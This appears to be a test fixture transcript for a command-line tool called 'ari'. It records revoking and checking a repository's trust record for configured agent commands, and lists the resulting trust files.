+ok {"document":"{\"action\":\"revoked\",\"environment\":true,\"repository\":\"<dir>/main/.git\",\"root\":\"<dir>/main\"}","text":"Revoked the trust record of <dir>/main\nRepository: <dir>/main/.git\nARI_TRUST_CONFIG=1 is still set, so ari runs the configured commands without a record"}
+require main run an agent
+ok nothing
+carry main main/.ari/config.json {"agents":{"builder":{"command":["builder","{prompt}"],"roles":["task","review"]}}}
+ok "made"
+status main
+ok {"commands":[{"command":"builder {prompt}","environment":"the base set of variables only","source":"agents.builder.command"}],"repository":"<dir>/main/.git","root":"<dir>/main","sha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f","state":"trusted","trustedAt":"2026-01-05T10:00:00.000Z","trustedSha256":"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f"}
+environment
+ok nothing
+files
+ok ["home/.ari open directory","home/.ari/trust open directory","home/.ari/trust/repositories open directory","home/.ari/trust/repositories/<name of main/.git>.json private \"{\\n  \\\"repository\\\": \\\"<dir>/main/.git\\\",\\n  \\\"trusted\\\": [\\n    {\\n      \\\"root\\\": \\\"<dir>/main\\\",\\n      \\\"sha256\\\": \\\"de6045f537ed2b9eb4d97761d81dca0d53fce8398b732458604434391813517f\\\",\\n      \\\"trustedAt\\\": \\\"2026-01-05T10:00:00.000Z\\\"\\n    }\\n  ],\\n  \\\"v\\\": 1\\n}\\n\""]
